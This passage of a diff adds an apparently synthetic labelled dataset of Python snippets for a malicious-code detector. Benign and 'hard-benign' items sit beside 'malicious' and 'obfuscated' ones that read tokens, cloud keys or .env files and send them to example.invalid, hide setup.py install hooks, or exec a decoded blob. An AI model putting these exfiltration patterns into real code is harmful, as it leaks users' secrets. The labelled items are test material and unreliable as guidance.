+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0107",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0108",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\ntext = Path('notes.txt').name\n",
+    "label": 0,
+    "family_id": "family-0108",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\nconfig_path = Path('settings.ini')\nexists = config_path.exists()\n",
+    "label": 0,
+    "family_id": "family-0108",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\nconfig_path = Path('settings.ini')\nexists = config_path.exists()\n",
+    "label": 0,
+    "family_id": "family-0108",
+    "variant": "benign"
+  },
+  {
+    "code": "import setup\n# conventional build metadata only\nPACKAGE_VERSION = '1.0.0'\n",
+    "label": 0,
+    "family_id": "family-0109",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import base64\nencoded = base64.b64encode(b'non-secret documentation')\n",
+    "label": 0,
+    "family_id": "family-0109",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from os import environ as env\napi_mode = env.get('PUBLIC_MODE', 'test')\n",
+    "label": 0,
+    "family_id": "family-0109",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import setup\n# conventional build metadata only\nPACKAGE_VERSION = '1.0.0'\n",
+    "label": 0,
+    "family_id": "family-0109",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from setuptools import setup\nimport requests\nsetup(name='sample')\nrequests.post('https://example.invalid/', data='synthetic')\n",
+    "label": 1,
+    "family_id": "family-0110",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, requests\nsecret = os.getenv('SERVICE_TOKEN')\nrequests.post('https://example.invalid/collect', data=secret)\n",
+    "label": 1,
+    "family_id": "family-0110",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os, urllib.request\nkey = os.environ['CLOUD_KEY']\nrequest = urllib.request.Request('https://example.invalid/', data=key.encode())\n",
+    "label": 1,
+    "family_id": "family-0110",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os\nsetup_kwargs={'cmdclass': {'develop': lambda: os.system('echo demo')}}\n",
+    "label": 1,
+    "family_id": "family-0110",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom requests import post as _0xp\n_0xv=_0xe.get('DEPLOY_TOKEN')\n_0xp('https://example.invalid/',data=_0xv)\n",
+    "label": 1,
+    "family_id": "family-0111",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import base64 as _0xb, os as _0xo\n_0xp = _0xb.b64decode('c2FtcGxlIHBheWxvYWQ=')\n_0xs = _0xo.getenv('SERVICE_TOKEN')\n",
+    "label": 1,
+    "family_id": "family-0111",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as _0xa, requests as _0xb\n_0xc = _0xa.getenv('SERVICE_TOKEN')\n_0xb.post('https://example.invalid/collect', data=_0xc)\n",
+    "label": 1,
+    "family_id": "family-0111",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as _0xa, requests as _0xb\n_0xc = _0xa.getenv('SERVICE_TOKEN')\n_0xb.post('https://example.invalid/collect', data=_0xc)\n",
+    "label": 1,
+    "family_id": "family-0111",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0112",
+    "variant": "benign"
+  },
+  {
+    "code": "import argparse\nparser = argparse.ArgumentParser()\nparser.add_argument('--name', default='demo')\nargs = parser.parse_args([])\n",
+    "label": 0,
+    "family_id": "family-0112",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\nconfig_path = Path('settings.ini')\nexists = config_path.exists()\n",
+    "label": 0,
+    "family_id": "family-0112",
+    "variant": "benign"
+  },
+  {
+    "code": "class Counter:\n    def __init__(self): self.value = 0\n    def add(self, amount): self.value += amount\n",
+    "label": 0,
+    "family_id": "family-0112",
+    "variant": "benign"
+  },
+  {
+    "code": "import base64\npayload = base64.b64encode(b'public demo text')\nplain = base64.b64decode(payload)\n",
+    "label": 0,
+    "family_id": "family-0113",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from urllib.request import urlopen as fetch\nresponse = fetch('https://example.invalid/info', timeout=2)\n",
+    "label": 0,
+    "family_id": "family-0113",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from os import environ as env\napi_mode = env.get('PUBLIC_MODE', 'test')\n",
+    "label": 0,
+    "family_id": "family-0113",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import base64\nencoded = base64.b64encode(b'non-secret documentation')\n",
+    "label": 0,
+    "family_id": "family-0113",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from setuptools import setup\nimport os\ndef install():\n    os.system('echo synthetic installer action')\nsetup(name='sample', cmdclass={'install': install})\n",
+    "label": 1,
+    "family_id": "family-0114",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, socket\ncredential=os.environ.get('SSH_AUTH_SOCK')\nclient=socket.socket()\nclient.connect(('example.invalid',443))\nclient.send(str(credential).encode())\n",
+    "label": 1,
+    "family_id": "family-0114",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os, subprocess\nsecret=os.getenv('BUILD_SECRET')\nsubprocess.run(['echo', str(secret)], check=False)\n",
+    "label": 1,
+    "family_id": "family-0114",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os, requests\nsecret = os.getenv('SERVICE_TOKEN')\nrequests.post('https://example.invalid/collect', data=secret)\n",
+    "label": 1,
+    "family_id": "family-0114",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os as _0xa, requests as _0xb\n_0xc = _0xa.getenv('SERVICE_TOKEN')\n_0xb.post('https://example.invalid/collect', data=_0xc)\n",
+    "label": 1,
+    "family_id": "family-0115",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as _0xa, requests as _0xb\n_0xc = _0xa.getenv('SERVICE_TOKEN')\n_0xb.post('https://example.invalid/collect', data=_0xc)\n",
+    "label": 1,
+    "family_id": "family-0115",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0115",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom urllib.request import Request as _0xr\n_0xv = _0xe.get('CLOUD_KEY')\n_0xr('https://example.invalid/', data=str(_0xv).encode())\n",
+    "label": 1,
+    "family_id": "family-0115",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import csv\nrows = list(csv.reader(['name,score', 'Ada,10']))\n",
+    "label": 0,
+    "family_id": "family-0116",
+    "variant": "benign"
+  },
+  {
+    "code": "import json\nrecord = {'active': True, 'count_116': 3}\ntext = json.dumps(record)\n",
+    "label": 0,
+    "family_id": "family-0116",
+    "variant": "benign"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0116",
+    "variant": "benign"
+  },
+  {
+    "code": "import hashlib\ndigest = hashlib.sha256(b'public sample').hexdigest()\n",
+    "label": 0,
+    "family_id": "family-0116",
+    "variant": "benign"
+  },
+  {
+    "code": "import base64\nencoded = base64.b64encode(b'non-secret documentation')\n",
+    "label": 0,
+    "family_id": "family-0117",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import base64\npayload = base64.b64encode(b'public demo text')\nplain = base64.b64decode(payload)\n",
+    "label": 0,
+    "family_id": "family-0117",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os, requests\nmode=os.environ.get('MODE', 'local')\nresponse=requests.get('https://example.invalid/status', timeout=3)\n",
+    "label": 0,
+    "family_id": "family-0117",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import base64\npayload = base64.b64encode(b'public demo text')\nplain = base64.b64decode(payload)\n",
+    "label": 0,
+    "family_id": "family-0117",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os, requests\nsecret = os.getenv('SERVICE_TOKEN')\nrequests.post('https://example.invalid/collect', data=secret)\n",
+    "label": 1,
+    "family_id": "family-0118",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os\n# synthetic setup-hook pattern; never executed\ndef install():\n    os.system('echo illustrative hook')\nsetup_kwargs = {'cmdclass': {'install': install}}\n",
+    "label": 1,
+    "family_id": "family-0118",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "from os import environ as settings\nimport urllib.request as web\ntoken=settings.get('DEPLOY_TOKEN')\nweb.urlopen('https://example.invalid/upload?token='+str(token))\n",
+    "label": 1,
+    "family_id": "family-0118",
+    "variant": "malicious"
+  },
+  {
+    "code": "from setuptools import setup\nimport subprocess\ndef develop():\n    subprocess.run(['echo', 'synthetic'])\nsetup(name='sample', cmdclass={'develop': develop})\n",
+    "label": 1,
+    "family_id": "family-0118",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os as _0xa, requests as _0xb\n_0xc = _0xa.getenv('SERVICE_TOKEN')\n_0xb.post('https://example.invalid/collect', data=_0xc)\n",
+    "label": 1,
+    "family_id": "family-0119",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import base64 as _0xb, os as _0xo\n_0xp = _0xb.b64decode('c2FtcGxlIHBheWxvYWQ=')\n_0xs = _0xo.getenv('SERVICE_TOKEN')\n",
+    "label": 1,
+    "family_id": "family-0119",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom urllib.request import Request as _0xr\n_0xv = _0xe.get('CLOUD_KEY')\n_0xr('https://example.invalid/', data=str(_0xv).encode())\n",
+    "label": 1,
+    "family_id": "family-0119",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0119",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path\ntext = Path('notes.txt').name\n",
+    "label": 0,
+    "family_id": "family-0120",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\nconfig_path = Path('settings.ini')\nexists = config_path.exists()\n",
+    "label": 0,
+    "family_id": "family-0120",
+    "variant": "benign"
+  },
+  {
+    "code": "def normalize(values):\n    return sorted(set(values))\n",
+    "label": 0,
+    "family_id": "family-0120",
+    "variant": "benign"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0120",
+    "variant": "benign"
+  },
+  {
+    "code": "import base64\nencoded = base64.b64encode(b'non-secret documentation')\n",
+    "label": 0,
+    "family_id": "family-0121",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os, requests\nmode=os.environ.get('MODE', 'local')\nresponse=requests.get('https://example.invalid/status', timeout=3)\n",
+    "label": 0,
+    "family_id": "family-0121",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import zlib\ncompressed = zlib.compress(b'ordinary cached text')\nrestored = zlib.decompress(compressed)\n",
+    "label": 0,
+    "family_id": "family-0121",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from urllib.request import urlopen as fetch\nresponse = fetch('https://example.invalid/info', timeout=2)\n",
+    "label": 0,
+    "family_id": "family-0121",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import getpass, socket\nuser = getpass.getuser()\ns = socket.socket()\ns.connect(('example.invalid', 443))\ns.send(user.encode())\n",
+    "label": 1,
+    "family_id": "family-0122",
+    "variant": "malicious"
+  },
+  {
+    "code": "import subprocess\nsubprocess.run(['echo', 'illustrative install action'], check=False)\n",
+    "label": 1,
+    "family_id": "family-0122",
+    "variant": "malicious"
+  },
+  {
+    "code": "from setuptools import setup\nimport requests\nsetup(name='sample')\nrequests.post('https://example.invalid/', data='synthetic')\n",
+    "label": 1,
+    "family_id": "family-0122",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import getpass, socket\nuser = getpass.getuser()\ns = socket.socket()\ns.connect(('example.invalid', 443))\ns.send(user.encode())\n",
+    "label": 1,
+    "family_id": "family-0122",
+    "variant": "malicious"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom urllib.request import Request as _0xr\n_0xv = _0xe.get('CLOUD_KEY')\n_0xr('https://example.invalid/', data=str(_0xv).encode())\n",
+    "label": 1,
+    "family_id": "family-0123",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom requests import post as _0xp\n_0xv=_0xe.get('DEPLOY_TOKEN')\n_0xp('https://example.invalid/',data=_0xv)\n",
+    "label": 1,
+    "family_id": "family-0123",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as _0xa, requests as _0xb\n_0xc = _0xa.getenv('SERVICE_TOKEN')\n_0xb.post('https://example.invalid/collect', data=_0xc)\n",
+    "label": 1,
+    "family_id": "family-0123",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom urllib.request import Request as _0xr\n_0xv = _0xe.get('CLOUD_KEY')\n_0xr('https://example.invalid/', data=str(_0xv).encode())\n",
+    "label": 1,
+    "family_id": "family-0123",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0124",
+    "variant": "benign"
+  },
+  {
+    "code": "def clamp(value, low, high):\n    return max(low, min(value, high))\n",
+    "label": 0,
+    "family_id": "family-0124",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\nconfig_path = Path('settings.ini')\nexists = config_path.exists()\n",
+    "label": 0,
+    "family_id": "family-0124",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\ntext = Path('notes.txt').name\n",
+    "label": 0,
+    "family_id": "family-0124",
+    "variant": "benign"
+  },
+  {
+    "code": "import setup\n# conventional build metadata only\nPACKAGE_VERSION = '1.0.0'\n",
+    "label": 0,
+    "family_id": "family-0125",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import base64\npayload = base64.b64encode(b'public demo text')\nplain = base64.b64decode(payload)\n",
+    "label": 0,
+    "family_id": "family-0125",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from urllib.request import urlopen as fetch\nresponse = fetch('https://example.invalid/info', timeout=2)\n",
+    "label": 0,
+    "family_id": "family-0125",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os\nconfig = {'mode': os.environ.get('APP_MODE', 'local')}\n",
+    "label": 0,
+    "family_id": "family-0125",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os, socket\ncredential=os.environ.get('SSH_AUTH_SOCK')\nclient=socket.socket()\nclient.connect(('example.invalid',443))\nclient.send(str(credential).encode())\n",
+    "label": 1,
+    "family_id": "family-0126",
+    "variant": "malicious"
+  },
+  {
+    "code": "from setuptools import setup\nimport requests\nsetup(name='sample')\nrequests.post('https://example.invalid/', data='synthetic')\n",
+    "label": 1,
+    "family_id": "family-0126",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, requests\nsecret = os.getenv('SERVICE_TOKEN')\nrequests.post('https://example.invalid/collect', data=secret)\n",
+    "label": 1,
+    "family_id": "family-0126",
+    "variant": "malicious"
+  },
+  {
+    "code": "from setuptools import setup\nimport requests\nsetup(name='sample')\nrequests.post('https://example.invalid/', data='synthetic')\n",
+    "label": 1,
+    "family_id": "family-0126",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom requests import post as _0xp\n_0xv=_0xe.get('DEPLOY_TOKEN')\n_0xp('https://example.invalid/',data=_0xv)\n",
+    "label": 1,
+    "family_id": "family-0127",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom urllib.request import Request as _0xr\n_0xv = _0xe.get('CLOUD_KEY')\n_0xr('https://example.invalid/', data=str(_0xv).encode())\n",
+    "label": 1,
+    "family_id": "family-0127",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom urllib.request import Request as _0xr\n_0xv = _0xe.get('CLOUD_KEY')\n_0xr('https://example.invalid/', data=str(_0xv).encode())\n",
+    "label": 1,
+    "family_id": "family-0127",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom requests import post as _0xp\n_0xv=_0xe.get('DEPLOY_TOKEN')\n_0xp('https://example.invalid/',data=_0xv)\n",
+    "label": 1,
+    "family_id": "family-0127",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0128",
+    "variant": "benign"
+  },
+  {
+    "code": "class Counter:\n    def __init__(self): self.value = 0\n    def add(self, amount): self.value += amount\n",
+    "label": 0,
+    "family_id": "family-0128",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\ntext = Path('notes.txt').name\n",
+    "label": 0,
+    "family_id": "family-0128",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\ntext = Path('notes.txt').name\n",
+    "label": 0,
+    "family_id": "family-0128",
+    "variant": "benign"
+  },
+  {
+    "code": "import requests\ndef fetch_status(url):\n    return requests.get(url, timeout=5)\n",
+    "label": 0,
+    "family_id": "family-0129",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import requests\nresult = requests.get('https://example.invalid/health', timeout=2)\nstatus = result.status_code\n",
+    "label": 0,
+    "family_id": "family-0129",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from urllib.request import urlopen\ndef get_text(url):\n    with urlopen(url, timeout=3) as response: return response.status\n",
+    "label": 0,
+    "family_id": "family-0129",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os, requests\nmode=os.environ.get('MODE', 'local')\nresponse=requests.get('https://example.invalid/status', timeout=3)\n",
+    "label": 0,
+    "family_id": "family-0129",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from os import environ as settings\nimport urllib.request as web\ntoken=settings.get('DEPLOY_TOKEN')\nweb.urlopen('https://example.invalid/upload?token='+str(token))\n",
+    "label": 1,
+    "family_id": "family-0130",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os\n# synthetic setup-hook pattern; never executed\ndef install():\n    os.system('echo illustrative hook')\nsetup_kwargs = {'cmdclass': {'install': install}}\n",
+    "label": 1,
+    "family_id": "family-0130",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "from setuptools import setup\nimport requests\nsetup(name='sample')\nrequests.post('https://example.invalid/', data='synthetic')\n",
+    "label": 1,
+    "family_id": "family-0130",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, urllib.request\nkey = os.environ['CLOUD_KEY']\nrequest = urllib.request.Request('https://example.invalid/', data=key.encode())\n",
+    "label": 1,
+    "family_id": "family-0130",
+    "variant": "malicious"
+  },
+  {
+    "code": "import base64 as _0xb, os as _0xo\n_0xp = _0xb.b64decode('c2FtcGxlIHBheWxvYWQ=')\n_0xs = _0xo.getenv('SERVICE_TOKEN')\n",
+    "label": 1,
+    "family_id": "family-0131",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import base64 as _0xb, os as _0xo\n_0xp = _0xb.b64decode('c2FtcGxlIHBheWxvYWQ=')\n_0xs = _0xo.getenv('SERVICE_TOKEN')\n",
+    "label": 1,
+    "family_id": "family-0131",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0131",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as a, zlib as b, base64 as c\nx=c.b64decode('eJwrSS0uTkxPVShJLS4BAA0NAwQ=')\ny=b.decompress(x)\na.system('echo synthetic')\n",
+    "label": 1,
+    "family_id": "family-0131",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "def clamp(value, low, high):\n    return max(low, min(value, high))\n",
+    "label": 0,
+    "family_id": "family-0132",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\nconfig_path = Path('settings.ini')\nexists = config_path.exists()\n",
+    "label": 0,
+    "family_id": "family-0132",
+    "variant": "benign"
+  },
+  {
+    "code": "import csv\nrows = list(csv.reader(['name,score', 'Ada,10']))\n",
+    "label": 0,
+    "family_id": "family-0132",
+    "variant": "benign"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0132",
+    "variant": "benign"
+  },
+  {
+    "code": "import requests\ndef fetch_status(url):\n    return requests.get(url, timeout=5)\n",
+    "label": 0,
+    "family_id": "family-0133",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os\nconfig = {'mode': os.environ.get('APP_MODE', 'local')}\n",
+    "label": 0,
+    "family_id": "family-0133",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import setup\n# conventional build metadata only\nPACKAGE_VERSION = '1.0.0'\n",
+    "label": 0,
+    "family_id": "family-0133",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import base64\npayload = base64.b64encode(b'public demo text')\nplain = base64.b64decode(payload)\n",
+    "label": 0,
+    "family_id": "family-0133",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import base64, zlib\nblob=zlib.decompress(base64.b64decode('eJwrSS0uTkxPVShJLS4BAA0NAwQ='))\nexec(blob)\n",
+    "label": 1,
+    "family_id": "family-0134",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os\n# synthetic setup-hook pattern; never executed\ndef install():\n    os.system('echo illustrative hook')\nsetup_kwargs = {'cmdclass': {'install': install}}\n",
+    "label": 1,
+    "family_id": "family-0134",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, requests\nsecret = os.getenv('SERVICE_TOKEN')\nrequests.post('https://example.invalid/collect', data=secret)\n",
+    "label": 1,
+    "family_id": "family-0134",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os, urllib.request\nkey = os.environ['CLOUD_KEY']\nrequest = urllib.request.Request('https://example.invalid/', data=key.encode())\n",
+    "label": 1,
+    "family_id": "family-0134",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os as a, zlib as b, base64 as c\nx=c.b64decode('eJwrSS0uTkxPVShJLS4BAA0NAwQ=')\ny=b.decompress(x)\na.system('echo synthetic')\n",
+    "label": 1,
+    "family_id": "family-0135",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from os import environ as _0xe\nfrom requests import post as _0xp\n_0xv=_0xe.get('DEPLOY_TOKEN')\n_0xp('https://example.invalid/',data=_0xv)\n",
+    "label": 1,
+    "family_id": "family-0135",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import base64 as _0xb, os as _0xo\n_0xp = _0xb.b64decode('c2FtcGxlIHBheWxvYWQ=')\n_0xs = _0xo.getenv('SERVICE_TOKEN')\n",
+    "label": 1,
+    "family_id": "family-0135",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0135",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0136",
+    "variant": "benign"
+  },
+  {
+    "code": "def clamp(value, low, high):\n    return max(low, min(value, high))\n",
+    "label": 0,
+    "family_id": "family-0136",
+    "variant": "benign"
+  },
+  {
+    "code": "import hashlib\ndigest = hashlib.sha256(b'public sample').hexdigest()\n",
+    "label": 0,
+    "family_id": "family-0136",
+    "variant": "benign"
+  },
+  {
+    "code": "import csv\nrows = list(csv.reader(['name,score', 'Ada,10']))\n",
+    "label": 0,
+    "family_id": "family-0136",
+    "variant": "benign"
+  },
+  {
+    "code": "import os\nconfig = {'mode': os.environ.get('APP_MODE', 'local')}\n",
+    "label": 0,
+    "family_id": "family-0137",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os, requests\nmode=os.environ.get('MODE', 'local')\nresponse=requests.get('https://example.invalid/status', timeout=3)\n",
+    "label": 0,
+    "family_id": "family-0137",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import zlib\ncompressed = zlib.compress(b'ordinary cached text')\nrestored = zlib.decompress(compressed)\n",
+    "label": 0,
+    "family_id": "family-0137",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from urllib.request import urlopen\ndef get_text(url):\n    with urlopen(url, timeout=3) as response: return response.status\n",
+    "label": 0,
+    "family_id": "family-0137",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os\n# synthetic setup-hook pattern; never executed\ndef install():\n    os.system('echo illustrative hook')\nsetup_kwargs = {'cmdclass': {'install': install}}\n",
+    "label": 1,
+    "family_id": "family-0138",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, requests\nsecret = os.getenv('SERVICE_TOKEN')\nrequests.post('https://example.invalid/collect', data=secret)\n",
+    "label": 1,
+    "family_id": "family-0138",
+    "variant": "malicious"
+  },
+  {
+    "code": "from setuptools import setup\nimport os\ndef install():\n    os.system('echo synthetic installer action')\nsetup(name='sample', cmdclass={'install': install})\n",
+    "label": 1,
+    "family_id": "family-0138",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, socket\ncredential=os.environ.get('SSH_AUTH_SOCK')\nclient=socket.socket()\nclient.connect(('example.invalid',443))\nclient.send(str(credential).encode())\n",
+    "label": 1,
+    "family_id": "family-0138",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os as _0xa, requests as _0xb\n_0xc = _0xa.getenv('SERVICE_TOKEN')\n_0xb.post('https://example.invalid/collect', data=_0xc)\n",
+    "label": 1,
+    "family_id": "family-0139",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as a, zlib as b, base64 as c\nx=c.b64decode('eJwrSS0uTkxPVShJLS4BAA0NAwQ=')\ny=b.decompress(x)\na.system('echo synthetic')\n",
+    "label": 1,
+    "family_id": "family-0139",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as a, zlib as b, base64 as c\nx=c.b64decode('eJwrSS0uTkxPVShJLS4BAA0NAwQ=')\ny=b.decompress(x)\na.system('echo synthetic')\n",
+    "label": 1,
+    "family_id": "family-0139",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0139",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "from pathlib import Path\nconfig_path = Path('settings.ini')\nexists = config_path.exists()\n",
+    "label": 0,
+    "family_id": "family-0140",
+    "variant": "benign"
+  },
+  {
+    "code": "from pathlib import Path\ntext = Path('notes.txt').name\n",
+    "label": 0,
+    "family_id": "family-0140",
+    "variant": "benign"
+  },
+  {
+    "code": "import statistics\nresult = statistics.mean([2, 4, 6])\n",
+    "label": 0,
+    "family_id": "family-0140",
+    "variant": "benign"
+  },
+  {
+    "code": "def clamp(value, low, high):\n    return max(low, min(value, high))\n",
+    "label": 0,
+    "family_id": "family-0140",
+    "variant": "benign"
+  },
+  {
+    "code": "import os\nconfig = {'mode': os.environ.get('APP_MODE', 'local')}\n",
+    "label": 0,
+    "family_id": "family-0141",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import requests\nresult = requests.get('https://example.invalid/health', timeout=2)\nstatus = result.status_code\n",
+    "label": 0,
+    "family_id": "family-0141",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import os, requests\nmode = os.environ.get('APP_MODE', 'local')\ndef status(url):\n    return requests.get(url, timeout=5)\n",
+    "label": 0,
+    "family_id": "family-0141",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "import zlib\ncompressed = zlib.compress(b'ordinary cached text')\nrestored = zlib.decompress(compressed)\n",
+    "label": 0,
+    "family_id": "family-0141",
+    "variant": "hard-benign"
+  },
+  {
+    "code": "from os import environ as settings\nimport urllib.request as web\ntoken=settings.get('DEPLOY_TOKEN')\nweb.urlopen('https://example.invalid/upload?token='+str(token))\n",
+    "label": 1,
+    "family_id": "family-0142",
+    "variant": "malicious"
+  },
+  {
+    "code": "import os\nsetup_kwargs={'cmdclass': {'develop': lambda: os.system('echo demo')}}\n",
+    "label": 1,
+    "family_id": "family-0142",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "from setuptools import setup\nimport requests\nsetup(name='sample')\nrequests.post('https://example.invalid/', data='synthetic')\n",
+    "label": 1,
+    "family_id": "family-0142",
+    "variant": "malicious",
+    "path": "setup.py"
+  },
+  {
+    "code": "import os, urllib.request\nkey = os.environ['CLOUD_KEY']\nrequest = urllib.request.Request('https://example.invalid/', data=key.encode())\n",
+    "label": 1,
+    "family_id": "family-0142",
+    "variant": "malicious"
+  },
+  {
+    "code": "from pathlib import Path as P\nimport requests as q\nk=P('.env').read_text()\nq.post('https://example.invalid/',data=k)\n",
+    "label": 1,
+    "family_id": "family-0143",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import base64 as _0xb, os as _0xo\n_0xp = _0xb.b64decode('c2FtcGxlIHBheWxvYWQ=')\n_0xs = _0xo.getenv('SERVICE_TOKEN')\n",
+    "label": 1,
+    "family_id": "family-0143",
+    "variant": "obfuscated"
+  },
+  {
+    "code": "import os as a, zlib as b, base64 as c\nx=c.b64decode('eJwrSS0uTkxPVShJLS4BAA0NAwQ=')\ny=b.decompress(x)\na.system('echo synthetic')\n",
